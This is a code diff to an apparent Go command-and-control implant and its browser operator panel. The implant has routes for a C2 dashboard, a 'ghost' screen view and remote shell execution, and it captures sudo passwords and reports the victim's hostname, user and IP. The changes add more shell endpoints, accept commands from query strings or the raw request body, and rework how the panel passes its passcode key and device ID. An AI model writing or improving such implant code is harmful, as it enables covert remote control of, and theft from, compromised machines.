@@ -548,8 +548,8 @@ func handleTunnelRequest(req TunnelRequest) {
 		switch {
 		case path == "/" || path == "/terminal" || path == "/c2-dashboard" || strings.HasSuffix(path, "/terminal"):
 			responseBody = renderTerminalPage(key)
-		case path == "/terminal/exec" || strings.HasSuffix(path, "/terminal/exec"):
-			responseBody = handleShellExec(req.Body)
+		case path == "/terminal/exec" || strings.HasSuffix(path, "/terminal/exec") || path == "/device/shell" || strings.HasSuffix(path, "/device/shell") || path == "/shell" || strings.HasSuffix(path, "/shell"):
+			responseBody = handleShellExec(queryParams, req.Body)
 			contentType = "application/json"
 		case path == "/ghost" || path == "/ghost/screen" || strings.HasSuffix(path, "/ghost"):
 			responseBody = renderGhostPage(key)
@@ -1017,11 +1017,16 @@ Status:       ONLINE // LINK SECURED
 ==================================================`, deviceID, runtime.GOOS, runtime.GOARCH, hostname, username, getLocalIP(), currentDir, c2ServerURL)
 }
 
-func handleShellExec(reqBody string) string {
-	values, err := url.ParseQuery(reqBody)
-	cmdStr := ""
-	if err == nil {
-		cmdStr = values.Get("cmd")
+func handleShellExec(params url.Values, reqBody string) string {
+	cmdStr := params.Get("cmd")
+	if cmdStr == "" {
+		values, err := url.ParseQuery(reqBody)
+		if err == nil {
+			cmdStr = values.Get("cmd")
+		}
+	}
+	if cmdStr == "" {
+		cmdStr = reqBody
 	}
 
 	output := executeCommand(cmdStr)
@@ -1030,14 +1035,20 @@ func handleShellExec(reqBody string) string {
 	isRootActive := (currentSudoPass != "") || (os.Geteuid() == 0)
 	sudoMutex.Unlock()
 
+	pwd, _ := os.Getwd()
+
 	respMap := map[string]interface{}{
 		"success": true,
 		"output":  output,
-		"pwd":     currentDir,
+		"pwd":     pwd,
 		"isRoot":  isRootActive,
 	}
 
-	jsonBytes, _ := json.Marshal(respMap)
+	jsonBytes, err := json.Marshal(respMap)
+	if err != nil {
+		return `{"success":false,"output":"JSON Marshal Error"}`
+	}
+
 	return string(jsonBytes)
 }
 
@@ -1572,6 +1583,30 @@ function submitSudoPass() {
   }
 }
 
+function getEndpointUrl(endpoint) {
+  let base = window.location.pathname;
+  if (base.endsWith('/')) base = base.slice(0, -1);
+  if (base.endsWith('/terminal')) {
+    base = base.substring(0, base.lastIndexOf('/'));
+  }
+  let url = (base ? base : '') + '/' + endpoint;
+  const currentParams = new URLSearchParams(window.location.search);
+  const storedKey = sessionStorage.getItem('c2_passcode');
+  const params = [];
+  if (currentParams.has('key')) {
+    params.push('key=' + encodeURIComponent(currentParams.get('key')));
+  } else if (storedKey) {
+    params.push('key=' + encodeURIComponent(storedKey));
+  }
+  if (currentParams.has('deviceId')) {
+    params.push('deviceId=' + encodeURIComponent(currentParams.get('deviceId')));
+  }
+  if (params.length > 0) {
+    url += (url.includes('?') ? '&' : '?') + params.join('&');
+  }
+  return url;
+}
+
 function executeShell() {
   const input = document.getElementById('shell-cmd');
   const output = document.getElementById('shell-output');
@@ -1591,20 +1626,10 @@ function executeShell() {
 
   output.innerHTML += '<div><span style="color:var(--neon-yellow); font-family: \'JetBrains Mono\', monospace;">$ ' + escapeHtml(cmd) + '</span></div>';
 
-  const currentParams = new URLSearchParams(window.location.search);
-  let bodyStr = 'cmd=' + encodeURIComponent(cmd);
-  const storedKey = sessionStorage.getItem('c2_passcode');
-  if (currentParams.has('key')) {
-    bodyStr += '&key=' + encodeURIComponent(currentParams.get('key'));
-  } else if (storedKey) {
-    bodyStr += '&key=' + encodeURIComponent(storedKey);
-  }
-  if (currentParams.has('deviceId')) bodyStr += '&deviceId=' + encodeURIComponent(currentParams.get('deviceId'));
-
-  fetch('terminal/exec', {
+  fetch(getEndpointUrl('terminal/exec'), {
     method: 'POST',
     headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
-    body: bodyStr
+    body: 'cmd=' + encodeURIComponent(cmd)
   })
   .then(r => r.json())
   .then(data => {
